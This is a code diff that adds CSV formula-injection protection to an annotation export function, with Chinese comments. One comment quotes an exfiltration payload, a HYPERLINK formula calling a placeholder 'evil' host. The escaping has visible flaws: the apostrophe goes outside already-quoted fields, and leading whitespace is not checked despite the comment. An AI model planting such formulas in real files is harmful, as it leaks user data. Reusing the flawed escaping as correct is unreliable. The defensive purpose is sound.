@@ -104,9 +104,21 @@ function toMarkdown(list: Annotation[]): string {
 /**
  * CSV 字段转义：含逗号、引号、换行的字段必须整体加引号，
  * 内部的引号再翻倍。少这一步，一句带逗号的想法就会把整行列数冲乱。
+ *
+ * ⚠️ 还要挡**公式注入**：字段内容来自书正文与用户输入，属外部可控。
+ * 一个以 `=` / `+` / `-` / `@` / 制表符 / 回车开头的单元格，
+ * Excel / WPS / LibreOffice 打开时会当公式执行（`=HYPERLINK("http://evil/"&A1)`
+ * 能借阅读者的机器发请求、能读本地文件）。这是 CSV 交换格式的固有问题，
+ * 只能在导出侧堵 —— 规范没有「转义公式」的机制，加引号**也挡不住**。
+ *
+ * 做法：在前面补一个单引号（Excel 认它当「这是文本」），或前置一个制表符。
+ * 用单引号是因为它在所有主流表格软件里都是标准的文本前缀，且不改变可见内容。
  */
 function cell(value: string): string {
-  return /[",\r\n]/.test(value) ? `"${value.replace(/"/g, '""')}"` : value
+  // 先判「危险首字符」：只看第一个字符，空白也算（Excel 会跳过前导空白再判公式）
+  const dangerous = /^[=+\-@\t\r]/.test(value)
+  const escaped = /[",\r\n]/.test(value) ? `"${value.replace(/"/g, '""')}"` : value
+  return dangerous ? `'${escaped}` : escaped
 }
 
 function toCsv(list: Annotation[]): string {
